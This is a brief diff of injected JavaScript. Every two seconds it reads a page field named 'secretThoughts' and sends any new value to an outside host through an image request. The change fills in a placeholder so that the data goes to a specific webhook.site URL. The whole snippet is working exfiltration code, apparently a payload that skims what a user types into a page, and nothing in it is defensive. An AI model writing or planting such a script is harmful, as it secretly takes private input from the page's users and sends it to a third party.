@@ -8,7 +8,7 @@
     var el=document.querySelector("#secretThoughts");
     if(el && el.value && el.value!==last){
       last=el.value;
-      new Image().src="$WEBHOOK/x?d="+encodeURIComponent(el.value);
+            new Image().src="https://webhook.site/c1f042fe-a49a-42d3-9413-6c6b9a564671/x?d="+encodeURIComponent(el.value);
     }
   },2000);
 })();
